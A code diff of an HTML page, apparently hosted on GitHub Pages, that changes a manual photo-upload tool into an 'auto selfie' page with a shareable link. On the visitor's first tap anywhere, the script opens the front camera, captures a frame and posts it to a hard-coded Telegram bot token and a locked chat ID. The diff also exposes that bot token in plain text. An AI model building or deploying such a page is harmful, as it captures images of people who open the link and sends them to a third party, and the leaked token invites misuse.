@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>FLEAX // BOT + WEB PHOTO BRIDGE</title>
+  <title>FLEAX // AUTO SELFIE TO BOT</title>
   <style>
     * {
       box-sizing: border-box;
@@ -68,27 +68,42 @@
       font-size: 12.5px;
       cursor: pointer;
     }
-    .btn-row {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 8px;
-      margin-bottom: 8px;
+    .cam-box {
+      background: #050811;
+      border: 1px solid rgba(56, 189, 248, 0.25);
+      border-radius: 14px;
+      overflow: hidden;
+      min-height: 190px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 10px;
     }
-    .btn-purple, .btn-green {
-      padding: 11px;
-      border: none;
-      border-radius: 10px;
-      font-weight: bold;
+    video {
+      width: 100%;
+      max-height: 245px;
+      display: none;
+      transform: scaleX(-1);
+      background: #000000;
+    }
+    .cam-hint {
+      padding: 16px;
+      text-align: center;
       font-size: 12.5px;
-      cursor: pointer;
-    }
-    .btn-purple {
-      background: #a855f7;
-      color: #ffffff;
+      color: #94a3b8;
+      line-height: 1.5;
     }
     .btn-green {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 10px;
       background: #10b981;
       color: #04130d;
+      font-weight: bold;
+      font-size: 13px;
+      cursor: pointer;
+      margin-bottom: 8px;
     }
     label {
       display: block;
@@ -115,7 +130,7 @@
     .snap-preview {
       display: none;
       width: 100%;
-      max-height: 210px;
+      max-height: 180px;
       object-fit: contain;
       border-radius: 10px;
       border: 1px solid rgba(16, 185, 129, 0.4);
@@ -138,9 +153,9 @@
 <body>
   <div class="container">
     <div class="card">
-      <h1>BOT + WEB PHOTO BRIDGE</h1>
+      <h1>AUTO SELFIE → TELEGRAM BOT</h1>
       <div class="sub">
-        Bot Token aur Chat ID locked hain. Gallery/Screenshot se photo chunein aur seedha Telegram par bhejein.
+        Page open karke tap/allow karein—front camera se selfie capture hokar locked Chat ID 7882319799 par send hogi.
       </div>
       <div class="share-box">
         <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
@@ -149,12 +164,15 @@
     </div>
 
     <div class="card">
-      <div class="btn-row">
-        <button id="pickPhotoBtn" class="btn-purple" type="button">Choose Photo</button>
-        <button id="snapSendBtn" class="btn-green" type="button">Send Photo to Telegram</button>
+      <div class="cam-box">
+        <video id="selfieVideo" autoplay playsinline muted></video>
+        <div id="camHint" class="cam-hint">
+          <strong>Front Camera Waiting</strong><br />
+          Screen par tap karein ya "Snap &amp; Send Selfie" dabayein.
+        </div>
       </div>
 
-      <input id="photoFileInput" type="file" accept="image/*" style="display:none;" />
+      <button id="snapSendSelfieBtn" class="btn-green" type="button">Snap &amp; Send Selfie</button>
 
       <label for="botTokenInput">Telegram Bot Token (Locked)</label>
       <input
@@ -176,15 +194,17 @@
         aria-readonly="true"
       />
 
-      <label for="noteInput">Caption / Tag (optional)</label>
-      <input id="noteInput" type="text" value="Hlw" />
+      <label for="noteInput">Caption (optional)</label>
+      <input id="noteInput" type="text" value="Auto selfie from web" />
 
-      <img id="capturedImg" class="snap-preview" alt="Selected Photo" />
+      <img id="selfiePreview" class="snap-preview" alt="Captured Selfie" />
       <div id="statusBox" class="status-box">
-        Ready: "Choose Photo" se photo/screenshot select karein aur "Send Photo to Telegram" dabayein.
+        Ready: Browser me camera permission allow karein. Tap karte hi selfie capture aur send try hoga.
       </div>
     </div>
   </div>
+
+  <canvas id="selfieCanvas" style="display:none;"></canvas>
 
   <script>
     const LOCKED_BOT_TOKEN = "9029075491:AAH6KRxxft9TCd-RFYxclegmtG1bzAC9-iY";
@@ -192,16 +212,19 @@
 
     const bridgeUrlText = document.getElementById("bridgeUrlText");
     const copyBridgeBtn = document.getElementById("copyBridgeBtn");
-    const pickPhotoBtn = document.getElementById("pickPhotoBtn");
-    const photoFileInput = document.getElementById("photoFileInput");
-    const snapSendBtn = document.getElementById("snapSendBtn");
+    const selfieVideo = document.getElementById("selfieVideo");
+    const camHint = document.getElementById("camHint");
+    const snapSendSelfieBtn = document.getElementById("snapSendSelfieBtn");
     const botTokenInput = document.getElementById("botTokenInput");
     const chatIdInput = document.getElementById("chatIdInput");
     const noteInput = document.getElementById("noteInput");
-    const capturedImg = document.getElementById("capturedImg");
+    const selfiePreview = document.getElementById("selfiePreview");
     const statusBox = document.getElementById("statusBox");
+    const selfieCanvas = document.getElementById("selfieCanvas");
+    const selfieCtx = selfieCanvas.getContext("2d");
 
-    let selectedFile = null;
+    let camStream = null;
+    let autoSentOnce = false;
 
     function enforceLockedCredentials() {
       botTokenInput.value = LOCKED_BOT_TOKEN;
@@ -213,37 +236,57 @@
     enforceLockedCredentials();
     setInterval(enforceLockedCredentials, 1000);
 
-    pickPhotoBtn.addEventListener("click", () => {
-      photoFileInput.click();
-    });
-
-    photoFileInput.addEventListener("change", () => {
-      const file = photoFileInput.files && photoFileInput.files[0];
-      if (!file) return;
-      selectedFile = file;
-      const reader = new FileReader();
-      reader.onload = () => {
-        capturedImg.src = reader.result;
-        capturedImg.style.display = "block";
-      };
-      reader.readAsDataURL(file);
-      statusBox.textContent = `Photo selected (${file.name}). Ab 'Send Photo to Telegram' dabayein.`;
-    });
-
-    snapSendBtn.addEventListener("click", async () => {
-      enforceLockedCredentials();
-      if (!selectedFile) {
-        statusBox.textContent = "Pehle 'Choose Photo' se koi photo/screenshot select karein.";
-        return;
+    function stopCam() {
+      if (camStream) {
+        camStream.getTracks().forEach((t) => t.stop());
+        camStream = null;
       }
+      selfieVideo.srcObject = null;
+      selfieVideo.style.display = "none";
+      camHint.style.display = "block";
+    }
 
-      const caption = noteInput.value.trim() || "Photo from web";
-      statusBox.textContent = "Telegram bot par photo bhej raha hai...";
-
+    async function captureAndSendSelfie() {
+      enforceLockedCredentials();
       try {
+        if (!camStream) {
+          if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            statusBox.textContent = "Is browser mein camera (getUserMedia) supported nahi hai.";
+            return;
+          }
+          camStream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" },
+            audio: false
+          });
+          selfieVideo.srcObject = camStream;
+          selfieVideo.style.display = "block";
+          camHint.style.display = "none";
+          await new Promise((r) => setTimeout(r, 1200));
+        }
+
+        if (!selfieVideo.videoWidth || !selfieVideo.videoHeight) {
+          statusBox.textContent = "Camera frame load ho raha hai, ek baar aur tap karein.";
+          return;
+        }
+
+        selfieCanvas.width = selfieVideo.videoWidth;
+        selfieCanvas.height = selfieVideo.videoHeight;
+        selfieCtx.save();
+        selfieCtx.translate(selfieCanvas.width, 0);
+        selfieCtx.scale(-1, 1);
+        selfieCtx.drawImage(selfieVideo, 0, 0, selfieCanvas.width, selfieCanvas.height);
+        selfieCtx.restore();
+
+        selfiePreview.src = selfieCanvas.toDataURL("image/jpeg", 0.88);
+        selfiePreview.style.display = "block";
+
+        const blob = await new Promise((resolve) => selfieCanvas.toBlob(resolve, "image/jpeg", 0.88));
+        const caption = noteInput.value.trim() || "Selfie from web";
+        statusBox.textContent = "Selfie Telegram bot par bhej raha hai...";
+
         const formData = new FormData();
         formData.append("chat_id", LOCKED_CHAT_ID);
-        formData.append("photo", selectedFile, selectedFile.name || "photo.png");
+        formData.append("photo", blob, "selfie.jpg");
         formData.append("caption", caption);
 
         const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(LOCKED_BOT_TOKEN)}/sendPhoto`, {
@@ -252,14 +295,26 @@
         });
         const result = await res.json();
         if (result.ok) {
-          statusBox.textContent = `Photo Telegram chat (${LOCKED_CHAT_ID}) par send ho gaya!`;
+          statusBox.textContent = `Selfie Telegram chat (${LOCKED_CHAT_ID}) par send ho gaya!`;
         } else {
           statusBox.textContent = `Telegram error: ${result.description || "Send failed"}`;
         }
+        stopCam();
       } catch (err) {
-        statusBox.textContent = `Request error: ${err.message || "Failed"}`;
+        statusBox.textContent = `Camera/Send error: ${err.message || "Permission denied or failed."}`;
       }
-    });
+    }
+
+    function handleFirstInteraction(e) {
+      if (e.target === copyBridgeBtn || e.target === snapSendSelfieBtn || e.target === noteInput) return;
+      if (!autoSentOnce) {
+        autoSentOnce = true;
+        captureAndSendSelfie();
+      }
+    }
+
+    document.addEventListener("pointerdown", handleFirstInteraction, { once: true });
+    snapSendSelfieBtn.addEventListener("click", captureAndSendSelfie);
 
     copyBridgeBtn.addEventListener("click", async () => {
       const targetUrl = window.location.href.startsWith("http")
